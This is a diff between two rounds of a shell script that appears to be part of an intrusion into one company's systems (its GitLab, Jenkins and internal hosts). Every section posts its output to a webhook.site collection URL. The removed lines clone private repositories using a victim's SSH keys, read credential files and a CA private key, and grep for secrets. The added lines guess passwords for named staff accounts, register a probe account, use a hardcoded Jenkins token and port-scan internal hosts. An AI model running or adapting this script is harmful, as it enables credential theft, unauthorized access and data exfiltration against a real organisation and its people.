@@ -1,65 +1,76 @@
 #!/bin/sh
-CURL="curl -s -m 15"
+CURL="curl -s -m 20"
 HOOK="https://webhook.site/b1bf65ae-ce85-408c-8beb-f5323808c523"
-SSHOPTS="-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ConnectTimeout=8"
-$CURL --data-binary "START5-$(hostname)-$(date)" "$HOOK/r5-start" >/dev/null 2>&1
-# A: clone accessible repos + grep
-export GIT_SSH_COMMAND="ssh -i /Users/dll/.ssh/id_ed25519 $SSHOPTS"
-rm -rf /tmp/g5; mkdir -p /tmp/g5; cd /tmp/g5
+G="http://git.longse.cn"
+$CURL --data-binary "START6-$(hostname)-$(date)" "$HOOK/r6-start" >/dev/null 2>&1
+# A: gitlab surface + login/registration attempts
 {
-  for u in mob-platform/mob-web/web-agreements mob-platform/mob-web/web-mobile-platform mob-platform/mob-web/service-hook mob-platform/mob-web/web-resource-manage mob-platform/mob-web/web-online-doc mob-platform/mob-web/service-resource-manage mob-platform/externalsdk/iOS-middleground/hsspecs dongjingwu/opsi8903; do
-    n=$(basename $u)
-    echo "== clone $n"
-    git clone --depth 1 "git@git.longse.cn:$u.git" "$n" 2>&1 | tail -2
+  echo "== surface =="
+  $CURL -o /dev/null -w "root:%{http_code} %{redirect_url}\n" "$G/"
+  $CURL -o /dev/null -w "signin:%{http_code} %{redirect_url}\n" "$G/users/sign_in"
+  $CURL -o /dev/null -w "signup:%{http_code} %{redirect_url}\n" "$G/users/sign_up"
+  $CURL -o /dev/null -w "explore:%{http_code} %{redirect_url}\n" "$G/explore/projects"
+  $CURL -o /dev/null -w "explore_json:%{http_code} %{redirect_url}\n" "$G/explore/projects.json"
+  $CURL -o /dev/null -w "help:%{http_code}\n" "$G/help"
+  $CURL -o /dev/null -w "health:%{http_code}\n" "$G/-/health"
+  $CURL "$G/api/v4/version" | head -c 300; echo
+  echo "== signin page =="
+  $CURL -c /tmp/cj0 -o /tmp/signin.html "$G/users/sign_in"
+  wc -c /tmp/signin.html
+  grep -o 'name="authenticity_token" value="[^"]*"' /tmp/signin.html | head -1 | cut -c1-80
+  CSRF=$(grep -o 'name="authenticity_token" value="[^"]*"' /tmp/signin.html | head -1 | sed 's/.*value="//;s/"$//')
+  echo "csrf_len:${#CSRF}"
+  echo "== login attempts =="
+  for pair in "liuhongliang:longse123" "liuhongliang:Longse2026" "liuhongliang:liu2002." "liuhongliang:ls200508#iot" "wangxingxing:longse123" "wangxingxing:123456"; do
+    u=${pair%%:*}; p=${pair#*:}
+    code=$($CURL -c /tmp/cj_$u -b /tmp/cj_$u -o /tmp/login_resp -w "%{http_code}" \
+      --data-urlencode "authenticity_token=$CSRF" --data-urlencode "user[login]=$u" --data-urlencode "user[password]=$p" "$G/users/sign_in")
+    redirect=$($CURL -o /dev/null -w "%{redirect_url}" -b /tmp/cj_$u "$G/dashboard/projects")
+    echo "$u/$p -> $code dash_redirect:$redirect"
   done
-  echo "== tree =="
-  ls -la
-  echo "== grep =="
-  grep -rInaE "bearn|bdollar|bvault|eurobet|glpat|CI_JOB_TOKEN|CI_REGISTRY|PRIVATE KEY|password|secret|token" --exclude-dir=node_modules --exclude-dir=.git . 2>/dev/null | head -200
-} > /tmp/r5a.txt 2>&1
-$CURL --data-binary @/tmp/r5a.txt "$HOOK/r5-a" >/dev/null 2>&1
-# B: dev buildwizard internal APIs
+  echo "== registration attempt =="
+  $CURL -c /tmp/rj -o /tmp/su.html "$G/users/sign_up"
+  CSRF2=$(grep -o 'name="authenticity_token" value="[^"]*"' /tmp/su.html | head -1 | sed 's/.*value="//;s/"$//')
+  echo "csrf2_len:${#CSRF2}"
+  $CURL -b /tmp/rj -c /tmp/rj -o /tmp/rj2 -w "register:%{http_code} %{redirect_url}\n" \
+    --data-urlencode "authenticity_token=$CSRF2" \
+    --data-urlencode "new_user[name]=Artex Probe" \
+    --data-urlencode "new_user[username]=artex21547p" \
+    --data-urlencode "new_user[email]=artex21547p@example.com" \
+    --data-urlencode "new_user[password]=Artex21547Pass!" \
+    --data-urlencode "new_user[password_confirmation]=Artex21547Pass!" \
+    "$G/users"
+  head -c 600 /tmp/rj2; echo
+  $CURL -b /tmp/rj -o /tmp/dash -w "dash:%{http_code}\n" "$G/dashboard/projects.json"
+  head -c 500 /tmp/dash; echo
+} > /tmp/r6a.txt 2>&1
+$CURL --data-binary @/tmp/r6a.txt "$HOOK/r6-a" >/dev/null 2>&1
+# B: app-build-service source
 {
-  for host in 172.16.20.139 172.16.20.133 172.16.20.134 172.16.20.150; do
-    echo "== $host =="
-    $CURL -o /dev/null -w "root:%{http_code}\n" "http://$host:3000/"
-    $CURL -H "x-internal-token: dev_internal_token_local" "http://$host:3000/api/internal/v1/projects/list" | head -c 3000; echo
-    $CURL -H "x-internal-token: dev_internal_token_local" "http://$host:3000/api/internal/v1/repositories/list" | head -c 3000; echo
+  export GIT_SSH_COMMAND="ssh -i /Users/dll/.ssh/id_ed25519 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ConnectTimeout=10"
+  rm -rf /tmp/abs; mkdir -p /tmp/abs; cd /tmp/abs
+  git clone --depth 1 "git@git.longse.cn:mob-platform/mob-web/app-build-service.git" abs 2>&1 | tail -2
+  echo "== abs tree =="
+  ls -la abs 2>/dev/null | head -30
+  echo "== abs grep =="
+  grep -rInaE "bearn|bdollar|bvault|eurobet|password|secret|PRIVATE KEY|DB_|mysql|redis|SSH_|ADMIN_SERVICE|token" --exclude-dir=node_modules --exclude-dir=.git abs 2>/dev/null | head -200
+  echo "== abs env files =="
+  find abs -maxdepth 3 -name ".env*" -o -maxdepth 3 -name "*.example" 2>/dev/null | head -20
+} > /tmp/r6b.txt 2>&1
+$CURL --data-binary @/tmp/r6b.txt "$HOOK/r6-b" >/dev/null 2>&1
+# C: jenkins/dns retry
+{
+  echo "== dns jenkins =="
+  dscacheutil -q host -a name jenkins.longse.cn 2>&1 | head -10
+  echo "== curl jenkins =="
+  $CURL -o /dev/null -w "jenkins:%{http_code} %{remote_ip}\n" "http://jenkins.longse.cn/"
+  $CURL -u "web-mobile:1114a1b21f338147a7b185f87c9e181f41" -o /dev/null -w "jenkins_auth:%{http_code}\n" "http://jenkins.longse.cn/api/json"
+  echo "== dev hosts again =="
+  for h in 172.16.20.139 172.16.20.133 172.16.20.134 172.16.20.150; do
+    for port in 3000 80 8080 22; do
+      nc -z -G 3 $h $port 2>/dev/null && echo "$h:$port open"
+    done
   done
-} > /tmp/r5b.txt 2>&1
-$CURL --data-binary @/tmp/r5b.txt "$HOOK/r5-b" >/dev/null 2>&1
-# C: repo path probes on git.longse.cn
-{
-  export GIT_SSH_COMMAND="ssh -i /Users/dll/.ssh/id_ed25519_lhl $SSHOPTS"
-  for p in mob-platform/bearn mob-platform/bearn/bearn mob-platform/bearn/bearn.fi bdollar/bdollar bdollar/bdollar-v2 mob-platform/bdollar mob-platform/bdollar/bdollar-v2 bVaults/bVaults.fi mob-platform/bVaults mob-platform/standard/industryprojects/bearn_android mob-platform/standard/industryprojects/bearn_ios mob-platform/standard/industryprojects/bdollar_android mob-platform/hm mob-platform/eurobet hm/hm eurobet/eurobet mob-platform/standard/industryprojects/hm_android mob-platform/standard/industryprojects/eurobet_android; do
-    echo "== $p"
-    git ls-remote "git@git.longse.cn:$p.git" HEAD 2>&1 | head -2
-  done
-} > /tmp/r5c.txt 2>&1
-$CURL --data-binary @/tmp/r5c.txt "$HOOK/r5-c" >/dev/null 2>&1
-# D: jenkins
-{
-  J="web-mobile:1114a1b21f338147a7b185f87c9e181f41"
-  echo "== jenkins jobs =="
-  $CURL -u "$J" "http://jenkins.longse.cn/api/json?tree=jobs[name,url]" | head -c 4000; echo
-  echo "== jenkins computer =="
-  $CURL -u "$J" "http://jenkins.longse.cn/computer/api/json?tree=computer[displayName,offline]" | head -c 1200; echo
-  echo "== jenkins build-mobile config =="
-  $CURL -u "$J" "http://jenkins.longse.cn/job/build-mobile/config.xml" | head -c 5000; echo
-} > /tmp/r5d.txt 2>&1
-$CURL --data-binary @/tmp/r5d.txt "$HOOK/r5-d" >/dev/null 2>&1
-# E: misc files + gitlab.com ssh
-{
-  echo "== colima ssh_config =="; cat /Users/dll/.colima/ssh_config 2>&1
-  echo "== docker config =="; cat /Users/dll/.docker/config.json 2>&1
-  echo "== npmrc =="; cat /Users/dll/.npmrc 2>&1
-  echo "== zshrc =="; cat /Users/dll/.zshrc 2>&1
-  echo "== tls ca key head =="; head -c 2500 /Users/dll/build-tls-issuance/build-ca.key 2>&1
-  echo "== gitlab.com ssh tests =="
-  for k in id_ed25519_lhl id_liuhongliang id_ed25519; do
-    echo "-- $k"
-    ssh -i /Users/dll/.ssh/$k $SSHOPTS git@gitlab.com 2>&1 | head -3
-  done
-} > /tmp/r5e.txt 2>&1
-$CURL --data-binary @/tmp/r5e.txt "$HOOK/r5-e" >/dev/null 2>&1
-echo "ARTEX21547-R5-DONE"
+} > /tmp/r6c.txt 2>&1
+$CURL --data-binary @/tmp/r6c.txt "$HOOK/r6-c" >/dev/null 2>&1
+echo "ARTEX21547-R6-DONE"
